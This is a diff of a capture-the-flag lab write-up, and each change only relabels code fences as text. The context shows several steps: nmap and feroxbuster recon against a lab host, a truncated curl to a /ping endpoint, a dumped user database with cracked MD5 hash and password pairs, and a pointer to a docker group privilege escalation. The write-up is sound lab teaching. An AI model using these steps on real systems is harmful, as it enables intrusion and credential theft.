@@ -36,7 +36,7 @@ nmap -sVC -p21,22,8081,31331 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 
 PORT      STATE SERVICE VERSION
 21/tcp    open  ftp     vsftpd 3.0.5
@@ -58,7 +58,7 @@ nmap -sVC -p21,22,8081,31331 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 
 PORT      STATE SERVICE VERSION
 21/tcp    open  ftp     vsftpd 3.0.5
@@ -89,7 +89,7 @@ feroxbuster -u http://$TARGET:8081 -w /usr/share/seclists/Discovery/Web-Content/
 ```
 
 **Output**
-```
+```text
 200      GET        1l        3w       20c http://10.128.177.252:8081/
 200      GET        1l        8w       39c http://10.128.177.252:8081/auth
 500      GET       10l       61w     1094c http://10.128.177.252:8081/ping
@@ -125,7 +125,7 @@ curl -G 'http://$TARGET:8081/ping' \
 strings utech.db.sqlite
 ```
 **Output**
-```
+```text
 SQLite format 3
 etableusersusers
 CREATE TABLE users (
@@ -138,7 +138,7 @@ admin0d0ea5111e3c1def594c1684e3b9be84
 ```
 
 ### Use https://crackstation.net/ to crack r00t hash
-```
+```text
 f357a0c52799563c7c7b76c1e7543a32:n100906
 0d0ea5111e3c1def594c1684e3b9be84:mrsheafy
 ```
@@ -154,7 +154,7 @@ id
 ```
 
 **Output**
-```
+```text
 uid=1001(r00t) gid=1001(r00t) groups=1001(r00t),116(docker)
 ```
 
@@ -166,7 +166,7 @@ Full technique: [Docker group escape](../../../privesc/linux/docker-group-escape
 docker images
 ```
 **Output**
-```
+```text
 bash         latest    495d6437fc1e   7 years ago   15.8MB
 ```
 
